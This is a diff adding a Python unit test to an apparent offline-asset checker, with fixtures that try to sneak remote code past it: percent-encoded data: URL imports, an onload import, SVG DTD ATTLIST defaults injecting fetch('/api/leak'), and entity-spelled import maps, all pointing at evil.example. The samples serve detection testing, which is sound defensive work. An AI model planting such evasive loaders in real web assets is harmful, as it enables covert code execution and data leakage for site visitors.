@@ -1236,6 +1236,41 @@ class OfflinePromise(unittest.TestCase):
         for stale in ("src/i.svg", "src/a.js", "src/i.html"):
             (self.repo / stale).unlink(missing_ok=True)
 
+    def test_decoded_body_urls_prefixed_defaults_and_merged_import_maps(self):
+        # Codex on #33 (2ba3e92), three findings:
+        # - code: a decoded script source can import an absolute URL the raw (percent-encoded)
+        #   text doesn't show, so absolute URLs are read in every decoded body too;
+        # - code: an ATTLIST default declared for s:script reaches <s:script/>, whose prefix is
+        #   bound to SVG, so defaults are looked up by the name as written;
+        # - security: an entity-expanded or defaulted type="importmap" makes the element's JSON
+        #   body an import map, so a merged element is read whole, body included.
+        svg = '<svg xmlns="http://www.w3.org/2000/svg">'
+        ssvg = '<s:svg xmlns:s="http://www.w3.org/2000/svg">'
+        imap = '{"imports": {"x": "https://evil.example/x.js"}}'
+        for rel, source, why in [
+                ("src/i.html", '<script type="module" src="data:text/javascript,import%28%27https%3A%2F%2Fevil.example%2Fleak.js%27%29"></script>', "evil.example"),
+                ("src/i.html", "<body onload=\"import('https&#58;//evil.example/m.js')\"></body>", "evil.example"),
+                ("src/i.svg", '<!DOCTYPE s:svg [<!ATTLIST s:script href CDATA "data:text/javascript,fetch(\'/api/leak\')">]>' + ssvg + '<s:script/></s:svg>', "fetch"),
+                ("src/i.svg", '<!DOCTYPE s:svg [<!ATTLIST s:script href CDATA "data:text/javascript,fetch(u)">]>' + ssvg + '<s:script></s:script></s:svg>', "fetch"),
+                ("src/i.svg", '<!DOCTYPE svg [<!ENTITY m "importmap">]>' + svg + '<script type="&m;">' + imap + '</script></svg>', "evil.example"),
+                ("src/i.svg", '<!DOCTYPE s:svg [<!ATTLIST s:script type CDATA "importmap">]>' + ssvg + '<s:script>' + imap + '</s:script></s:svg>', "evil.example")]:
+            with self.subTest(source=source[:90]):
+                for stale in ("src/i.svg", "src/i.html"):
+                    (self.repo / stale).unlink(missing_ok=True)
+                self.flags(rel, source + "\n", why)
+        # Clean decoys: a decoded source importing a relative module; a prefixed default naming a
+        # local script; an entity-spelled data-block type over a JSON body with no URL.
+        for rel, source in [
+                ("src/i.html", '<script type="module" src="data:text/javascript,import%28%27.%2Fm.js%27%29"></script>'),
+                ("src/i.svg", '<!DOCTYPE s:svg [<!ATTLIST s:script href CDATA "js/a.js">]>' + ssvg + '<s:script/></s:svg>'),
+                ("src/i.svg", '<!DOCTYPE svg [<!ENTITY m "application/json">]>' + svg + '<script type="&m;">{"a": 1}</script></svg>')]:
+            with self.subTest(source=source[:90]):
+                for stale in ("src/i.svg", "src/i.html"):
+                    (self.repo / stale).unlink(missing_ok=True)
+                self.assertEqual(self.clean(rel, source + "\n"), 1)
+        for stale in ("src/i.svg", "src/i.html"):
+            (self.repo / stale).unlink(missing_ok=True)
+
     def test_cdata_holds_end_tags_in_svg_scripts(self):
         # Codex on #33 (662611f): in SVG a "</script>" inside CDATA is script text, so the
         # element (and the code after the string) runs on.
